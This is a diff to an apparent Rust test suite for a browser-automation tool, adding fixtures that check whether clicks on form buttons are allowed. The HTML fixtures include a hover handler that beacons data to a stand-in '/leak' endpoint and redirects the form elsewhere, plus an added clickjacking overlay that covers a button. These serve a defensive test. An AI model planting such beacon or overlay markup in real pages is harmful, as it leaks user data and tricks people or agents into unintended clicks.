@@ -432,6 +432,8 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         r#"<form method="post" action="/saved">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button>Save</button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form method="post" action="/framed"><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'"><iframe srcdoc="<style>*{{margin:0;width:100%;height:100%}}</style><form action='/other'><button></button></form>"></iframe>Framed</button></form>
         <form method="post" action="?refund=none"><button>Query</button></form>
+        <form><button aria-disabled="true">Off</button></form>
+        <div style="position:relative;width:200px;height:50px"><form><button style="width:200px;height:50px">Under</button></form><div style="position:absolute;inset:0">Terms changed</div></div>
         <script>customElements.define('x-terms', class extends HTMLElement {{ static formAssociated = true }})</script>
         <form><x-terms name="refund"></x-terms><button>Custom</button></form>
         <form><label>{long}<input name="terms"></label><button>Clipped</button></form><form><button aria-label="{long}">Pay</button></form>
@@ -477,6 +479,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         "Custom",
         "Clipped",
         "Query",
+        "Off",
         clipped.as_str(),
     ] {
         let target = find(&page, "button", name);
@@ -489,6 +492,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     }
     for (name, use_original, request) in [
         ("Save", false, "r123456789abd"),
+        ("Under", true, "r123456789abf"),
         ("Framed", true, "r123456789abe"),
         ("Save", true, "r123456789abc"),
     ] {
@@ -529,6 +533,8 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
             assert!(policy.starts_with("combobox \"Policy\" (submitted as \"policy\")"));
             assert!(policy.contains("Strict") && policy.contains("strict"));
             assert!(fields[2].as_str().unwrap().ends_with("/saved\""));
+        } else if name == "Under" {
+            assert_eq!(result.unwrap_err().code, "covered_target");
         } else if use_original {
             result.unwrap();
             let page = host.look("observe", id, json!({})).await;
